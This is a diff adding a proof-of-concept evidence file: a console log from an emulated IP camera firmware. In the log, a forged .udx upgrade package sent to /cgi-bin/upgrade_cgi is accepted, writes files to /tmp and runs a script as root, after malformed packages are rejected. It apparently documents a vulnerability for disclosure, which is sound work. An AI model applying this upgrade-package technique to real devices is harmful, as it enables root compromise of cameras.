@@ -1,0 +1,101 @@
+# poc/evidence/console_excerpt.txt - guest console (ttyAMA0) of the same VM, "console.log:<line>: <text>";
+# lines matching the repeated audio/sensor error patterns are omitted, nothing else was changed.
+,---- boot
+    1  [    0.063509] /cpus/cpu@0 missing clock-frequency property
+    2  [    0.063872] /cpus/cpu@1 missing clock-frequency property
+    3  === LAB: temporary init ===
+    4  Linux lab-arm 6.1.0-50-armmp #1 SMP Debian 6.1.176-1 (2026-07-02) armv7l GNU/Linux
+    5  === LAB: unmodified vendor program ===
+    6  	linux-vdso.so.1 (0xbef95000)
+    7  	libdl.so.2 => /lib/libdl.so.2 (0xb6f1e000)
+    8  	librt.so.1 => /lib/librt.so.1 (0xb6f1b000)
+    9  	libpthread.so.0 => /lib/libpthread.so.0 (0xb6f18000)
+   10  	libcrypto.so.1.0.0 => /lib/libcrypto.so.1.0.0 (0xb6da0000)
+   11  	libssl.so.1.0.0 => /lib/libssl.so.1.0.0 (0xb6d40000)
+   12  	libiv_core.so => /lib/libiv_core.so (0xb6cb0000)
+   13  	libiv_memory.so => /lib/libiv_memory.so (0xb6c90000)
+   14  	libivlpr.so => /lib/libivlpr.so (0xb69b0000)
+   15  	libstdc++.so.6 => /lib/libstdc++.so.6 (0xb67f9000)
+   16  	libm.so.6 => /lib/libm.so.6 (0xb6794000)
+   17  	libgcc_s.so.1 => /lib/libgcc_s.so.1 (0xb6774000)
+   18  	libc.so.6 => /lib/libc.so.6 (0xb65f2000)
+   19  	/lib/ld-linux.so.3 (0xb6f23000)
+   20  70bb580b61f9f82cfc014356b597ce94  /usr/ix3000
+   21  === LAB: launching unmodified /usr/ix3000 ===
+   22  SS_SYSLOG_Task started!
+,---- unauth+badlen
+ 5813  Bruteforce checker: IP=10.0.2.2(), errorCount=0
+ 5814  2026-12-29 00:48:47 <DEBUG > Request: /, invalid auth '' ''
+ 5830  websDone(401): path = /, url = /, sid = 1
+ 5851  socket err(-1): Hostname:time.nist.gov!
+ 5853  2026-12-29 00:48:47 <ERROR > ipdsGetAddrInfo:359: errcode=-1. getaddrinfo call failed: Temporary failure in name resolution: name="time.nist.gov"; service="123"
+ 5854  2026-12-29 00:48:47 <ERROR > ipdsResolvePeer:163: previous function call returned errcode=-1.
+ 5856  2026-12-29 00:48:47 <ERROR > ipdsGetPeerFamily:713: previous function call returned errcode=-1.
+ 5857  2026-12-29 00:48:47 <ERROR > ipdsSocketConnectUdp:782: previous function call returned errcode=-1.
+ 5858  2026-12-29 00:48:47 <ERROR > ntp_open_socket:156: previous function call returned errcode=-1.
+ 5859  2026-12-29 00:48:47 <ERROR > Unable to sync time with ntp server time.nist.gov, timezone 21
+ 5911  2026-12-29 00:48:47 <DEBUG > Request: /cgi-bin/upgrade_cgi?&e8ecc76a, invalid auth '' ''
+ 5912  Bruteforce checker: IP=10.0.2.2(10.0.2.2), errorCount=1
+ 5916  websDone(401): path = /cgi-bin/upgrade_cgi, url = /cgi-bin/upgrade_cgi?&e8ecc76a, sid = 1
+ 5919  2026-12-29 00:48:47 <DEBUG > Request: /, userLevel = 3
+ 5922  websDone(302): path = /, url = /, sid = 1
+ 5925  2026-12-29 00:48:47 <DEBUG > Request: /cgi-bin/upgrade_cgi?&d4411a52, userLevel = 3
+ 5926  upgrade_cgi: filename = poc_bad_len.udx!
+ 5928  ...................Upgrade!...................
+ 5930  Filename=/poc_bad_len.udx  ....... fileLen:1515
+ 5932  ===SS_RECORD_Pause(0) called!
+ 5933  2026-12-29 00:48:47 <NOTICE> UpdateFileFun :(1) ip:0, port:0, type:16, name:/poc_bad_len.udx, len:1515
+ 5934  ===SS_RECORD_Resume(0) called!
+ 5936  2026-12-29 00:48:47 <ERROR > Invalid firmware file length 1515(99999)
+ 5937  2026-12-29 00:48:47 <ERROR > Upgrade file poc_bad_len.udx is invalid!
+ 5938  websDone(200): path = /cgi-bin/upgrade_cgi, url = /cgi-bin/upgrade_cgi?&d4411a52, sid = 1
+,---- badmagic
+ 7035  2026-12-29 00:48:51 <DEBUG > Request: /cgi-bin/upgrade_cgi?&9710c26e, userLevel = 3
+ 7036  upgrade_cgi: filename = poc_bad_magic.udx!
+ 7038  ...................Upgrade!...................
+ 7040  Filename=/poc_bad_magic.udx  ....... fileLen:1515
+ 7043  2026-12-29 00:48:51 <NOTICE> UpdateFileFun :(1) ip:0, port:0, type:16, name:/poc_bad_magic.udx, len:1515
+ 7044  ===SS_RECORD_Pause(0) called!
+ 7045  ===SS_RECORD_Resume(0) called!
+ 7046  2026-12-29 00:48:51 <ERROR > Unable to update firmware, invalid header flags 12345679 12345678
+ 7049  websDone(200): path = /cgi-bin/upgrade_cgi, url = /cgi-bin/upgrade_cgi?&9710c26e, sid = 1
+ 7051  2026-12-29 00:48:51 <ERROR > Upgrade file poc_bad_magic.udx is invalid!
+,---- poc
+ 8158  2026-12-29 00:48:55 <DEBUG > Request: /cgi-bin/upgrade_cgi?&0d8a2c87, userLevel = 3
+ 8160  upgrade_cgi: filename = poc.udx!
+ 8162  ...................Upgrade!...................
+ 8165  Filename=/poc.udx  ....... fileLen:1515
+ 8166  2026-12-29 00:48:55 <NOTICE> UpdateFileFun :(1) ip:0, port:0, type:16, name:/poc.udx, len:1515
+ 8167  ===SS_RECORD_Pause(0) called!
+ 8169  2026-12-29 00:48:55 <DEBUG > Ready SS_NETMAIN_Update_PathFileEx
+ 8184  SS_NETMAIN_WriteFileToFlash: /tmp/b09_22_written_by_udx nWriteLen=90, nFileLen=90
+ 8189  2026-12-29 00:48:55 <INFO  > EVENT:000:SS_NETMAIN_Update_PathFileEx: /tmp/b09_22_written_by_udx success
+ 8206  SS_NETMAIN_WriteFileToFlash: /tmp/run_once.sh nWriteLen=785, nFileLen=785
+ 8222  2026-12-29 00:48:55 <DEBUG > UPDATE PathFileEx DONE!
+ 8223  2026-12-29 00:48:55 <INFO  > EVENT:000:Firmware upgrade file /poc.udx success
+ 8226  websDone(200): path = /cgi-bin/upgrade_cgi, url = /cgi-bin/upgrade_cgi?&0d8a2c87, sid = 1
+ 8229  2026-12-29 00:48:55 <NOTICE> SS_PUB_SetRebootDVS ----------------- ../../hi35xx-ipc-dvs/webserver/webhttpcgi.c, 7221
+ 8231  B09-22 POC MARKER: forged .udx accepted, run_once.sh record is executing
+ 8232  B09-22 POC MARKER: Uid:	0	0	0	0 uid=0(root) gid=0(root)
+ 8233  B09-22 POC MARKER: files written from the package records:
+ 8234  -rwxrwxrwx    1 root     root            90 Dec 29 00:48 /tmp/b09_22_written_by_udx
+ 8235  -rwxrwxrwx    1 root     root           785 Dec 29 00:48 /tmp/run_once.sh
+ 8236  B09-22 POC MARKER: content of the other record (/tmp/b09_22_written_by_udx): this file was written by an attacker-controlled .udx record (SS_NETMAIN_WriteFileToFlash)
+ 8244  [../../hi35xx-platform/onvif/ss_onvif_api.c, 209] Stop onvif discovery...
+ 8245  2026-12-29 00:48:55 <WARN  > stop onvif discovery...
+ 8246  ..bye...usDataLen=1020......
+ 8247  ..bye...ret=1020......
+ 8248  send onvif  bye msg end...
+ 8249  2026-12-29 00:48:55 <NOTICE> RestartDVS......main.c ,2431 ,0
+ 8250  2026-12-29 00:48:55 <DEBUG > SS_LOG_WriteToDisk: count=2
+ 8251  2026-12-29 00:48:55 <NOTICE> DEVICE RESTART!
+ 8252  ###SS_SIP_Stop called!
+ 8253  ###SS_NETTOOL_Release_Dhcp called!
+ 8254  2026-12-29 00:48:55 <NOTICE> busybox-lib: udhcpc: unicasting a release of 10.0.2.15 to 10.0.2.2
+ 8255  2026-12-29 00:48:55 <NOTICE> busybox-lib: udhcpc: sending release
+ 8256  2026-12-29 00:48:55 <NOTICE> busybox-lib: udhcpc: entering released state
+ 8257  send onvif  probe msg end.......discovery_state=4...
+ 8260  2026-12-29 00:48:55 <WARN  > rebooting ...
+,---- reboot
+ 8260  2026-12-29 00:48:55 <WARN  > rebooting ...
+ 8263  [   45.534407] reboot: Restarting system
